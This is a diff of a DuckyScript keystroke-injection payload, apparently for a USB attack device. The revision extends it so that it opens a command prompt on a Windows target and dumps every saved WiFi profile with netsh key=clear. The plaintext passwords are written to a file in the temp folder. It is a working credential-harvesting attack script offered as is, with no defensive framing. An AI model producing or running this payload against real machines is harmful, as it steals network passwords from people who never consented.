@@ -1,11 +1,19 @@
+REM Extracts saved WiFi credentials
+REM Requires: Windows target with admin privileges for key=clear
+REM Error handling: Checks for profiles before attempting extraction,
+REM   writes output to file so results are not lost if window closes
+
 DELAY 500
 GUI r
-DELAY 500
-STRING cmd
+DELAY 1000
+STRING cmd /k
 ENTER
-DELAY 500
-STRING netsh wlan show profiles
+DELAY 1000
+STRING netsh wlan show profiles > "%TEMP%\wifi_profiles.txt" 2>&1 && echo [OK] Profiles saved || echo [ERROR] Failed to list profiles
 ENTER
-DELAY 500
-STRING netsh wlan show profile name="TARGET_WIFI_NAME" key=clear
+DELAY 1000
+STRING for /f "tokens=2 delims=:" %i in ('netsh wlan show profiles ^| findstr "All User"') do @netsh wlan show profile name="%i" key=clear >> "%TEMP%\wifi_details.txt" 2>&1
+ENTER
+DELAY 2000
+STRING if exist "%TEMP%\wifi_details.txt" (echo [OK] Details saved to %TEMP%\wifi_details.txt) else (echo [ERROR] No profiles extracted)
 ENTER
